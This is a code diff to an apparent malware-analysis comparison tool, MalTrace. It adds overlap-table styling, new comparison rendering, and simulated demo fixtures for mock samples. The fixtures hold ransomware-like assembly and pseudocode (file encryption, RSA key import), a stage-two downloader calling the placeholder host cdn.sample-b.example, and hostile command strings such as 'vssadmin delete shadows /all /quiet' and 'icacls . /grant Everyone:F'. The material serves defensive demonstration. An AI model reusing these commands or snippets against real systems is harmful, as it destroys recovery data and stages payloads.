@@ -591,6 +591,24 @@ body:is([data-room=standard],[data-room=expert]) main>section#threat-intel{displ
 @media(max-width:760px){.rp-stage,.rp-lists{grid-template-columns:1fr}}
 /* V44 intelligence */
 .intel-page{max-width:1280px;margin:0 auto}.intel-page .sb-tablist{margin:10px 0}
+/* Comparison ownership, technique overlap and code excerpts */
+.owner-metrics .metric small{display:block;color:var(--muted);font-size:.78rem;margin-top:3px}
+.owner-metrics .owner-shared{border-left:4px solid #5b9cff}.owner-metrics .owner-mine{border-left:4px solid #3fb98f}.owner-metrics .owner-theirs{border-left:4px solid #c97d2e}
+.overlap-wrap{max-height:440px;overflow:auto;border:1px solid var(--line);border-radius:9px}
+.overlap-table{width:100%;border-collapse:collapse;font-size:.88rem}.overlap-table th{position:sticky;top:0;background:var(--surface);text-align:left;padding:8px;border-bottom:1px solid var(--line)}
+.overlap-table td{padding:8px;border-bottom:1px solid var(--line);vertical-align:top}.overlap-table td strong{display:block}
+.overlap-excerpt{display:block;color:var(--muted);font-size:.8rem;word-break:break-word}.overlap-table .pill{margin-top:4px;display:inline-block}
+.overlap-tag{display:inline-block;border-radius:999px;padding:2px 9px;font-size:.78rem;border:1px solid var(--line);white-space:nowrap}
+.overlap-tag-shared{border-color:#5b9cff}.overlap-tag-mine{border-color:#3fb98f}.overlap-tag-theirs{border-color:#c97d2e}
+.match-card .proof{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:12px}
+.proof-side{border:1px solid var(--line);border-radius:9px;padding:10px;min-width:0}.proof-side h4{margin:0}.proof-owner{margin:0 0 6px;font-size:.78rem;text-transform:uppercase;letter-spacing:.05em;color:var(--muted)}
+.proof-mine{border-top:3px solid #3fb98f}.proof-theirs{border-top:3px solid #c97d2e}
+.code-excerpt{margin-top:8px}.code-excerpt h5{margin:8px 0 4px}.code-origin{margin:0;font-size:.82rem}.code-flag{margin:4px 0;font-size:.8rem;color:#e8c26a}
+.code-excerpt pre{margin:0;padding:9px;white-space:pre;overflow:auto;max-height:280px;font-size:.8rem}
+.code-pair{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:10px;margin-top:8px}.code-owner{margin:0 0 4px}
+@media(max-width:700px){.match-card .proof,.code-pair{grid-template-columns:1fr}
+ .overlap-table thead{display:none}.overlap-table tr{display:block;border-bottom:1px solid var(--line);padding:6px 0}.overlap-table td{display:block;border:0;padding:3px 8px}
+ .overlap-table td::before{content:attr(data-label);display:block;font-size:.72rem;text-transform:uppercase;letter-spacing:.05em;color:var(--muted)}}
 /* Demo Center (Demo & Validation Suite 2.0) */
 .demo-page{max-width:1240px;margin:0 auto}.demo-page h1{display:flex;align-items:center;gap:10px}.dc-nav{display:flex;flex-wrap:wrap;gap:6px;margin:12px 0}
 .dc-group{margin-top:24px}.dc-group h2{margin:0 0 10px}
@@ -932,7 +950,7 @@ node server.mjs</pre>
 <div id="intel-body"></div>
 </section>
 <section id="compare-workspace" data-workspace="compare" aria-labelledby="compare-title">
-<header class="aura-banner compare-hero"><div class="intro-copy"><p class="eyebrow">MalTrace workspace</p><h1 id="compare-title" tabindex="-1">Compare Findings</h1><p>Compare local reports or MITRE ATT&amp;CK profiles side by side. See how it performs on a labeled synthetic dataset: <a href="#benchmark" id="benchmark-open">Benchmark results</a>. Guided demonstrations with synthetic and benign fixtures: <a href="#demo-center" id="demo-center-open">Demo Center</a>.</p></div><svg class="aura-lines" viewBox="0 0 430 246" fill="none" stroke="currentColor" stroke-opacity=".60" stroke-width=".8" aria-hidden="true"><use href="#aura-contours"/></svg></header>
+<header class="aura-banner compare-hero"><div class="intro-copy"><p class="eyebrow">MalTrace workspace</p><h1 id="compare-title" tabindex="-1">Compare Findings</h1><p>Compare local reports or MITRE ATT&amp;CK profiles side by side. Try the <a href="#demo-center" id="demo-center-open">Demo Center</a> or see <a href="#benchmark" id="benchmark-open">Benchmark results</a> on synthetic data.</p></div><svg class="aura-lines" viewBox="0 0 430 246" fill="none" stroke="currentColor" stroke-opacity=".60" stroke-width=".8" aria-hidden="true"><use href="#aura-contours"/></svg></header>
 <section class="panel pad compare-controls" aria-label="Comparison setup">
 <div class="compare-controls-head"><h2>Choose what to compare</h2><div class="toolbar compare-actions"><button id="load" type="button" class="button primary"><svg class="ph-icon" aria-hidden="true" focusable="false" viewBox="0 0 256 256"><use href="#ph-upload-simple"/></svg><span id="report-import-label">Import JSON reports</span></button>
 <input type="file" id="files" accept=".json,application/json" multiple hidden></div></div>
@@ -1120,21 +1138,94 @@ function setPublicBookmark(uid,save){
  try{localStorage.setItem(publicBookmarkKey,JSON.stringify([...publicBookmarks]))}
  catch{bookmarkMessage+=' Browser storage is unavailable; change applies to this session.'}
 }
+// Built-in demo samples: simulated, inert evidence (no file exists or ran). Indicators use reserved .example
+// domains and documentation IP ranges. Sample A shares many techniques with the bundled WannaCry ATT&CK profile so
+// "Report vs. public profile" has something to explain; technique overlap is never attribution.
+const demoT=(time,api,actor,path,outcome='success')=>({time:'2026-12-01 09:00:'+time,api,actor,path,role:'',outcome,value:''});
+const demoN=(kind,target,port,actor,time)=>({kind,protocol:kind==='dns'?'DNS':kind==='http'?'HTTP':'TCP',target,port:String(port),path:'network.'+kind,actor,time:'2026-12-01 09:00:'+time,value:''});
+// Simulated code excerpts for the demo findings (written for the demo; not decompiled from any file).
+const demoCode=(f,fn,address,assembly,pseudocode)=>({...f,code:{function:fn,address,assembly,pseudocode,origin:'Simulated Ghidra-style excerpt for the built-in demo'}});
+const demoSample=(name,size,architecture)=>({name,sha256:null,sha1:null,md5:null,size,type:'Simulated sample metadata (no file exists)',architecture});
 const demo=[
- {schema:'maltrace/v1',name:'Sample C',demo:true,findings:[
- feature('write-file','Writes files','static','Simulated capa: C · function 0x401020')]},
- {schema:'maltrace/v1',name:'Sample A',demo:true,findings:[
+ {schema:'maltrace/v1',name:'Sample C',demo:true,sample:demoSample('sample-c.exe',212992,'x86'),findings:[
+ feature('write-file','Writes files','static','Simulated capa: C · function 0x401020'),
+ demoCode(feature('attack-t1486','Data Encrypted for Impact','static','Simulated capa: C · function 0x4013a0 · rule "encrypt data using AES" with a file enumeration loop'),'encrypt_file','0x4013a0',
+  'push ebp\nmov  ebp, esp\nsub  esp, 0x220\npush 0x20                 ; CRYPT_EXPORTABLE\npush dword [ebp+0x0c]     ; hKey (AES-128)\ncall dword [CryptEncrypt]\ntest eax, eax\nje   0x401420             ; encryption failed\npush dword [ebp-0x210]    ; bytes written\ncall dword [WriteFile]\nadd  dword [ebp-0x20c], 0x200\ncmp  dword [ebp-0x20c], esi\njb   0x4013c8             ; next 512-byte block',
+  'int encrypt_file(HANDLE file, HCRYPTKEY key, DWORD size) {\n  BYTE buf[0x210]; DWORD len;\n  for (DWORD off = 0; off < size; off += 0x200) {\n    ReadFile(file, buf, 0x200, &len, NULL);\n    if (!CryptEncrypt(key, 0, off + 0x200 >= size, 0, buf, &len, sizeof buf))\n      return -1;\n    WriteFile(file, buf, len, &len, NULL);\n  }\n  return 0;\n}'),
+ demoCode(feature('attack-t1573.002','Asymmetric Cryptography','static','Simulated capa: C · function 0x401ad0 · imports CryptImportKey with an embedded RSA public key blob'),'load_public_key','0x401ad0',
+  'push 0\npush 0\npush 0x114               ; blob length\npush offset g_rsa_blob    ; PUBLICKEYBLOB in .rdata\npush dword [ebp+0x08]     ; hProv\ncall dword [CryptImportKey]',
+  'BOOL load_public_key(HCRYPTPROV prov, HCRYPTKEY *out) {\n  return CryptImportKey(prov, g_rsa_blob, 0x114, 0, 0, out);\n}'),
+ demoCode(feature('attack-t1083','File and Directory Discovery','static','Simulated capa: C · function 0x401200 · FindFirstFileW / FindNextFileW loop'),'walk_folder','0x401200',
+  'lea  eax, [ebp-0x250]     ; WIN32_FIND_DATAW\npush eax\npush dword [ebp+0x08]     ; L"C:\\Users\\*"\ncall dword [FindFirstFileW]\ncmp  eax, -1\nje   0x401290\n@next:\ncall 0x401300             ; visit_entry\ncall dword [FindNextFileW]\ntest eax, eax\njne  @next',
+  'void walk_folder(LPCWSTR pattern) {\n  WIN32_FIND_DATAW fd;\n  HANDLE h = FindFirstFileW(pattern, &fd);\n  if (h == INVALID_HANDLE_VALUE) return;\n  do { visit_entry(&fd); } while (FindNextFileW(h, &fd));\n  FindClose(h);\n}'),
+ demoCode(feature('attack-t1222.001','Windows Permissions','static','Simulated capa: C · string "icacls . /grant Everyone:F /T /C /Q" at 0x40c118'),'grant_all','0x401610',
+  'push 0                    ; SW_HIDE\npush 0x40c118             ; "icacls . /grant Everyone:F /T /C /Q"\ncall 0x401700             ; run_hidden',
+  'void grant_all(void) {\n  run_hidden((char *)0x40c118);\n}'),
+ feature('attack-t1564.001','Hidden Files and Directories','static','Simulated capa: C · string "attrib +h ." at 0x40c140'),
+ feature('attack-t1027.002','Software Packing','static','Simulated capa: C · section .rsrc entropy 7.9 with a compressed payload resource')]},
+ {schema:'maltrace/v1',name:'Sample A',demo:true,sample:demoSample('sample-a.exe',3514368,'x86'),findings:[
  feature('write-file','Writes files','static','Simulated capa: A · function 0x402010'),
  feature('read-settings','Reads local settings','static','Simulated capa: A · function 0x402070'),
+ demoCode(feature('attack-t1486','Data Encrypted for Impact','static','Simulated capa: A · function 0x4023f0 · rule "encrypt data using AES"'),'encrypt_file','0x4023f0',
+  'push ebp\nmov  ebp, esp\nsub  esp, 0x10220\npush 0x10000             ; 64 KiB chunks\npush dword [ebp+0x0c]     ; hKey (AES-128)\ncall dword [CryptEncrypt]\ntest eax, eax\nje   0x402470             ; encryption failed\npush dword [ebp-0x10210]  ; bytes written\ncall dword [WriteFile]\nadd  dword [ebp-0x1020c], 0x10000\ncmp  dword [ebp-0x1020c], esi\njb   0x402418             ; next chunk',
+  'int encrypt_file(HANDLE file, HCRYPTKEY key, DWORD size) {\n  static BYTE buf[0x10010]; DWORD len;\n  for (DWORD off = 0; off < size; off += 0x10000) {\n    ReadFile(file, buf, 0x10000, &len, NULL);\n    if (!CryptEncrypt(key, 0, off + 0x10000 >= size, 0, buf, &len, sizeof buf))\n      return -1;\n    WriteFile(file, buf, len, &len, NULL);\n  }\n  return 0;\n}'),
+ demoCode(feature('attack-t1573.002','Asymmetric Cryptography','static','Simulated capa: A · function 0x402b40 · CryptImportKey with an embedded RSA public key blob'),'load_public_key','0x402b40',
+  'push 0\npush 0\npush 0x114               ; blob length\npush offset g_rsa_blob    ; PUBLICKEYBLOB in .rdata\npush dword [ebp+0x08]     ; hProv\ncall dword [CryptImportKey]',
+  'BOOL load_public_key(HCRYPTPROV prov, HCRYPTKEY *out) {\n  return CryptImportKey(prov, g_rsa_blob, 0x114, 0, 0, out);\n}'),
+ demoCode(feature('attack-t1222.001','Windows Permissions','static','Simulated capa: A · string "icacls . /grant Everyone:F /T /C /Q"'),'grant_all','0x402e10',
+  'push 0                    ; SW_HIDE\npush offset aIcacls       ; "icacls . /grant Everyone:F /T /C /Q"\ncall 0x402f00             ; run_hidden',
+  'void grant_all(void) {\n  run_hidden("icacls . /grant Everyone:F /T /C /Q");\n}'),
+ feature('attack-t1016','System Network Configuration Discovery','static','Simulated capa: A · function 0x403100 · GetAdaptersInfo'),
  feature('startup-file','Creates a file in the Startup folder','dynamic','Simulated sandbox: A · event 18 · file created in the Startup folder'),
- feature('startup-execution','Startup file runs at login','dynamic','Simulated sandbox: A · event 23 · process observed after login')]},
- {schema:'maltrace/v1',name:'Sample B',demo:true,findings:[
+ feature('startup-execution','Startup file runs at login','dynamic','Simulated sandbox: A · event 23 · process observed after login'),
+ feature('attack-t1543.003','Windows Service','dynamic','Simulated sandbox: A · behavior.summary.created_services[0] · service "SampleADemoSvc" created'),
+ feature('attack-t1486','Data Encrypted for Impact','dynamic','Simulated sandbox: A · events 31–54 · 24 lab documents rewritten with the .demo-locked extension'),
+ feature('attack-t1490','Inhibit System Recovery','dynamic','Simulated sandbox: A · event 27 · vssadmin.exe delete shadows /all /quiet'),
+ feature('attack-t1489','Service Stop','dynamic','Simulated sandbox: A · event 26 · net stop of a lab database service'),
+ feature('attack-t1564.001','Hidden Files and Directories','dynamic','Simulated sandbox: A · event 21 · attrib.exe +h on the working folder'),
+ feature('attack-t1083','File and Directory Discovery','dynamic','Simulated sandbox: A · events 29–30 · enumeration of C:/Users/Demo/Documents'),
+ feature('attack-t1018','Remote System Discovery','dynamic','Simulated sandbox: A · events 40–43 · TCP 445 connection attempts to four documentation addresses')],
+  telemetry:{networkAvailable:true,truncated:false,timelineTruncated:false,
+   processes:[{pid:4100,ppid:1880,name:'sample-a.exe',path:'C:/Users/Demo/Downloads/sample-a.exe'},{pid:4132,ppid:4100,name:'cmd.exe',path:'C:/Windows/System32/cmd.exe'},
+    {pid:4140,ppid:4132,name:'vssadmin.exe',path:'C:/Windows/System32/vssadmin.exe'},{pid:4148,ppid:4100,name:'attrib.exe',path:'C:/Windows/System32/attrib.exe'},
+    {pid:4156,ppid:4100,name:'icacls.exe',path:'C:/Windows/System32/icacls.exe'},{pid:4164,ppid:4100,name:'sample-a-svc.exe',path:'C:/ProgramData/SampleA/sample-a-svc.exe'}],
+   timeline:[demoT('01','CreateFileW','sample-a.exe','C:/Users/Demo/AppData/Roaming/Microsoft/Windows/Start Menu/Programs/Startup/sample-a.lnk'),
+    demoT('02','CreateProcessW','sample-a.exe','C:/Windows/System32/attrib.exe'),demoT('03','CreateProcessW','sample-a.exe','C:/Windows/System32/icacls.exe'),
+    demoT('04','CreateServiceW','sample-a.exe','SampleADemoSvc'),demoT('05','ControlService','sample-a.exe','LabDatabaseDemo'),
+    demoT('06','CreateProcessW','cmd.exe','C:/Windows/System32/vssadmin.exe'),demoT('08','FindFirstFileW','sample-a.exe','C:/Users/Demo/Documents'),
+    demoT('09','CreateFileW','sample-a.exe','C:/Users/Demo/Documents/report-01.docx.demo-locked'),demoT('10','CreateFileW','sample-a.exe','C:/Users/Demo/Documents/README-DEMO.txt'),
+    demoT('11','RegSetValueExW','sample-a.exe','HKCU/Software/SampleADemo/Id')],
+   records:[demoN('dns','update.sample-a.example',53,'sample-a.exe','07'),demoN('packet','198.51.100.7',443,'sample-a.exe','07'),
+    ...[20,21,22,23].map(n=>demoN('attempt','192.0.2.'+n,445,'sample-a-svc.exe','12'))]}},
+ {schema:'maltrace/v1',name:'Sample B',demo:true,sample:demoSample('sample-b.exe',184320,'x64'),findings:[
  feature('write-file','Writes files','static','Simulated capa: B · function 0x401700'),
- feature('temp-file','Creates a temporary file','dynamic','Simulated sandbox: B · event 7 · file created in the Temp folder')]},
- {schema:'maltrace/v1',name:'Benign control',demo:true,findings:[
+ demoCode(feature('attack-t1105','Ingress Tool Transfer','static','Simulated capa: B · function 0x401900 · URLDownloadToFileW'),'fetch_stage2','0x401900',
+  'sub  rsp, 0x28\nxor  r9d, r9d\nlea  r8, [rel aTempStage2]  ; L"%TEMP%\\stage2.bin"\nlea  rdx, [rel aUrl]         ; L"http://cdn.sample-b.example/s2"\nxor  ecx, ecx\ncall [rel URLDownloadToFileW]\nadd  rsp, 0x28\nret',
+  'HRESULT fetch_stage2(void) {\n  return URLDownloadToFileW(NULL, L"http://cdn.sample-b.example/s2",\n                            L"%TEMP%\\stage2.bin", 0, NULL);\n}'),
+ feature('attack-t1027','Obfuscated Files or Information','static','Simulated capa: B · XOR-encoded strings at 0x40b000'),
+ feature('attack-t1016','System Network Configuration Discovery','static','Simulated capa: B · function 0x401c40 · GetAdaptersInfo'),
+ feature('temp-file','Creates a temporary file','dynamic','Simulated sandbox: B · event 7 · file created in the Temp folder'),
+ feature('attack-t1105','Ingress Tool Transfer','dynamic','Simulated sandbox: B · event 9 · stage2.bin downloaded from cdn.sample-b.example'),
+ feature('attack-t1059.003','Windows Command Shell','dynamic','Simulated sandbox: B · event 11 · cmd.exe /c start stage2.exe'),
+ feature('attack-t1547.001','Registry Run Keys / Startup Folder','dynamic','Simulated sandbox: B · event 13 · HKCU Run value "SampleBUpdate"'),
+ feature('attack-t1083','File and Directory Discovery','dynamic','Simulated sandbox: B · event 15 · listing of C:/Users/Demo/Desktop')],
+  telemetry:{networkAvailable:true,truncated:false,timelineTruncated:false,
+   processes:[{pid:5200,ppid:1880,name:'sample-b.exe',path:'C:/Users/Demo/Downloads/sample-b.exe'},{pid:5216,ppid:5200,name:'cmd.exe',path:'C:/Windows/System32/cmd.exe'},{pid:5232,ppid:5216,name:'stage2.exe',path:'C:/Users/Demo/AppData/Local/Temp/stage2.exe'}],
+   timeline:[demoT('01','CreateFileW','sample-b.exe','C:/Users/Demo/AppData/Local/Temp/sb-0001.tmp'),demoT('02','URLDownloadToFileW','sample-b.exe','C:/Users/Demo/AppData/Local/Temp/stage2.bin'),
+    demoT('03','MoveFileW','sample-b.exe','C:/Users/Demo/AppData/Local/Temp/stage2.exe'),demoT('04','CreateProcessW','sample-b.exe','C:/Windows/System32/cmd.exe'),
+    demoT('05','CreateProcessW','cmd.exe','C:/Users/Demo/AppData/Local/Temp/stage2.exe'),demoT('06','RegSetValueExW','stage2.exe','HKCU/Software/Microsoft/Windows/CurrentVersion/Run/SampleBUpdate')],
+   records:[demoN('dns','cdn.sample-b.example',53,'sample-b.exe','02'),demoN('http','cdn.sample-b.example',80,'sample-b.exe','02'),demoN('packet','203.0.113.40',80,'sample-b.exe','02')]}},
+ {schema:'maltrace/v1',name:'Benign control',demo:true,sample:demoSample('benign-notes.exe',1048576,'x64'),findings:[
  feature('write-file','Writes files','static','Simulated capa: benign control · function 0x405000'),
  feature('read-settings','Reads local settings','static','Simulated capa: benign control · function 0x405010'),
- feature('settings-file','Saves a settings file','dynamic','Simulated sandbox: benign control · event 6 · local settings saved')]}];
+ feature('gui-app','Standard GUI application imports','static','Simulated capa: benign control · user32.dll CreateWindowExW, comdlg32.dll GetSaveFileNameW'),
+ feature('attack-t1083','File and Directory Discovery','static','Simulated capa: benign control · function 0x405400 · Open dialog folder listing'),
+ feature('settings-file','Saves a settings file','dynamic','Simulated sandbox: benign control · event 6 · local settings saved'),
+ feature('attack-t1082','System Information Discovery','dynamic','Simulated sandbox: benign control · event 2 · GetVersionExW at start-up')],
+  telemetry:{networkAvailable:true,truncated:false,timelineTruncated:false,
+   processes:[{pid:3300,ppid:1880,name:'benign-notes.exe',path:'C:/Program Files/BenignNotes/benign-notes.exe'}],
+   timeline:[demoT('01','GetVersionExW','benign-notes.exe','system'),demoT('02','CreateFileW','benign-notes.exe','C:/Users/Demo/AppData/Roaming/BenignNotes/settings.ini')],
+   records:[demoN('dns','updates.benign-notes.example',53,'benign-notes.exe','03')]}}];
 const sandboxDemo=feature('startup-file','Creates a file in the Startup folder','dynamic','Simulated sandbox: C · event 12 · file created in the Startup folder');
 const example={schema:'maltrace/v1',name:'Example report',findings:[feature('write-file','Writes files','static','Example · function 0x401000'),feature('startup-file','Creates a file in the Startup folder','dynamic','Example · event 4 · Startup folder')]};
 function parseReports(raw,restoring=false){
@@ -1494,12 +1585,14 @@ function renderProfiles(query,mode){
  const scoreNote=row.score===null?'Not enough mapped evidence to calculate similarity.'
    :row.matched.length+' shared / '+row.union+' distinct techniques across both sides.';
  body.append(assessmentBox(query,row.score===null?'Not comparable':publicScore(row.score),scoreNote));
- const metrics=el('div','metrics');
- for(const [value,label] of [
-   [row.matched.length+' / '+row.p.entries.length+' profile techniques','Shared'],
-   [row.reportOnly.length,'In this report only'],
-   [row.profileOnly.length,'In this profile only']]){
-   const tile=el('div','metric');tile.append(el('strong','',value),el('span','',label));metrics.append(tile);
+ // Ownership is always named: the report (left) and the MITRE profile (right).
+ const mine=query.name,theirs=row.p.name;
+ const metrics=el('div','metrics owner-metrics');
+ for(const [value,label,sub,cls] of [
+   [row.matched.length+' of '+row.p.entries.length+' '+theirs+' techniques','Shared by both',mine+' and the '+theirs+' profile','shared'],
+   [row.reportOnly.length,'Only in '+mine,'Your report · not documented for '+theirs,'mine'],
+   [row.profileOnly.length,'Only in '+theirs,'MITRE ATT&CK profile · not found in '+mine+' under this filter','theirs']]){
+   const tile=el('div','metric owner-'+cls);tile.append(el('strong','',String(value)),el('span','',label),el('small','',sub));metrics.append(tile);
  }
  body.append(metrics);
  const note=el('div','note');
@@ -1507,41 +1600,58 @@ function renderProfiles(query,mode){
    el('p','muted','Similarity uses the exact Enterprise ATT&CK IDs shared by both sides, divided by all distinct IDs in the current view. A missing mapping may reflect limited evidence. This score is not a malware family probability.'));
  body.append(note,profileWhy(query,row,q,mode));
  const isDetailed=compareView==='detailed';
+ // Technique overlap: every ID with the side it comes from.
+ const short=t=>t.length>110?t.slice(0,107)+'…':t;
+ const overlap=el('section','compare-block overlap');overlap.id='technique-overlap';
+ overlap.append(el('h3','result-title','Where each technique comes from'),
+   el('p','muted','Left column: '+mine+' (your report, with the evidence type and an excerpt). Right column: '+theirs+' (techniques MITRE documents for this public profile). "—" means the technique is not present on that side.'));
+ const table=el('table','overlap-table');table.setAttribute('aria-label','Technique overlap between '+mine+' and '+theirs);
+ const head=el('tr');for(const h of ['Technique',mine+' · your report',theirs+' · MITRE profile','Result'])head.append(el('th','',h));
+ const thead=el('thead');thead.append(head);const tbody=el('tbody');
+ const rowsOut=[...row.matched.map(([id])=>[id,'shared']),...row.reportOnly.map(id=>[id,'mine']),...row.profileOnly.map(([id])=>[id,'theirs'])];
+ for(const [id,side] of rowsOut){
+   const tr=el('tr','overlap-'+side);const fs=q.get(id)||[];
+   const t=el('td');t.dataset.label='Technique';t.append(attackTechniqueLink(id),document.createTextNode(' '+(techniques[id]||attackTechniqueCatalog[id]||'')));
+   const left=el('td');left.dataset.label=mine;
+   if(fs.length){left.append(el('strong','',[...new Set(fs.map(f=>kind(f)))].join(' + ')));fs.slice(0,2).forEach(f=>left.append(el('span','overlap-excerpt',short(f.evidence))));if(fs.some(f=>f.code))left.append(el('span','pill','Code excerpt'))}
+   else left.append(el('span','muted','— not found'));
+   const right=el('td');right.dataset.label=theirs;right.append(side==='mine'?el('span','muted','— not documented'):el('span','','Documented by MITRE'));
+   const res=el('td');res.dataset.label='Result';res.append(el('span','overlap-tag overlap-tag-'+side,side==='shared'?'Shared by both':side==='mine'?'Only in '+mine:'Only in '+theirs));
+   tr.append(t,left,right,res);tbody.append(tr);
+ }
+ table.append(thead,tbody);const wrap=el('div','overlap-wrap');wrap.append(table);overlap.append(wrap);body.append(overlap);
+ // Where they match: report evidence (with any code excerpt the report supplies) beside the profile documentation.
  if(row.matched.length){
-   body.append(el('h3','result-title','Matching evidence'));
-   if(!isDetailed){
-     const list=el('ul','public-match-list');
-     for(const [id] of row.matched){const li=el('li');li.append(attackTechniqueLink(id));list.append(li)}
-     body.append(list,el('p','muted','Select Detailed to inspect the report evidence for each match.'));
-   }else row.matched.forEach(([id,summary],idx)=>{
-     const d=el('details');d.open=idx===0;
-     const label=el('summary','',techniques[id]);label.append(el('span','badge',id.toUpperCase()));d.append(label);
-     const proof=el('div','proof'),l=el('div'),r=el('div');
-     l.append(el('strong','',query.name));
-     q.get(id).forEach(f=>l.append(el('p','',kind(f)+': '+f.evidence)));
-     r.append(el('strong','',row.p.name+' · MITRE'),el('p','',documentedUsage[row.p.uid]?.[id.toUpperCase()]??summary),
-       attackTechniqueLink(id),' · ',referenceLink('Source mapping',row.p.url+'#techniques'));
+   body.append(el('h3','result-title','Where they match'),el('p','muted','Each card puts the evidence from '+mine+' beside what MITRE documents for '+theirs+'.'));
+   const cap=isDetailed?row.matched.length:3;
+   // Matches whose report evidence includes a code excerpt come first, so code is visible without expanding.
+   const withCode=([id])=>(q.get(id)||[]).some(f=>f.code)?1:0;
+   const ordered=row.matched.slice().sort((x,y)=>withCode(y)-withCode(x));
+   ordered.slice(0,cap).forEach(([id,summary],idx)=>{
+     const d=el('details','match-card');d.open=idx<3;
+     const label=el('summary','',(techniques[id]||attackTechniqueCatalog[id])+' ');label.append(el('span','badge',id.toUpperCase()));d.append(label);
+     const proof=el('div','proof'),l=el('div','proof-side proof-mine'),r=el('div','proof-side proof-theirs');
+     l.append(el('h4','',mine),el('p','proof-owner','Your report'));
+     for(const f of q.get(id)){
+       l.append(el('p','',kind(f)+': '+f.evidence));
+       if(f.references?.length)l.append(el('p','evidence-path','Source field: '+f.references.slice(0,3).join(' · ')));
+       l.append(codeExcerptView(query,f)||el('p','muted','No code excerpt: the report records none for this finding.'));
+     }
+     r.append(el('h4','',theirs),el('p','proof-owner','MITRE ATT&CK public profile'),el('p','',documentedUsage[row.p.uid]?.[id.toUpperCase()]??summary),
+       attackTechniqueLink(id),' · ',referenceLink('Source mapping',row.p.url+'#techniques'),
+       el('p','muted','No code: public profiles document techniques, not executable code.'));
      proof.append(l,r);d.append(proof);body.append(d);
    });
- }
- if(isDetailed){
-   for(const [label,ids,explainer] of [
-     ['In this report only',row.reportOnly,'These IDs are mapped in the report but are not documented for this public profile.'],
-     ['In this profile only',row.profileOnly.map(([id])=>id),'These IDs are documented for the public profile but are not confirmed in the report under the current filter.']]){
-     const d=el('details');d.append(el('summary','',label+' ('+ids.length+')'),el('p','muted',explainer));
-     if(ids.length){
-       const ul=el('ul');
-       for(const id of ids){const li=el('li','',techniques[id]+' · ');li.append(attackTechniqueLink(id));ul.append(li)}
-       d.append(ul);
-     }
-     body.append(d);
+   if(row.matched.length>cap){
+     const more=el('p','muted','Showing '+cap+' of '+row.matched.length+' matches. Select Detailed to see every match: ');
+     ordered.slice(cap).forEach(([id],i)=>{if(i)more.append(' ');more.append(attackTechniqueLink(id))});body.append(more);
    }
  }
  appendDeferredReportModules(body,()=>{
    const sharedTechniques=row.matched.flatMap(([id,summary])=>q.get(id).map(f=>({id,left:kind(f)+': '+f.evidence,right:'Public profile: '+summary})));
    return [cvssContext(query,row.p,true),responsePanel(query,row.p,sharedTechniques,isDetailed),networkPanel(query,row.p,true,isDetailed)];
  },rankingDelta(query,row,rows,mode,'weighted',true));
- if(isDetailed)body.append(el('p','muted','Code unavailable for public profiles. No executable or function bytes are provided.'),reviewEditor(query),comparisonContext(query,row.p,true));
+ if(isDetailed)body.append(reviewEditor(query),comparisonContext(query,row.p,true));
  body.append(publicCatalogNote());detail.append(body);
 }
 function addSandbox(){
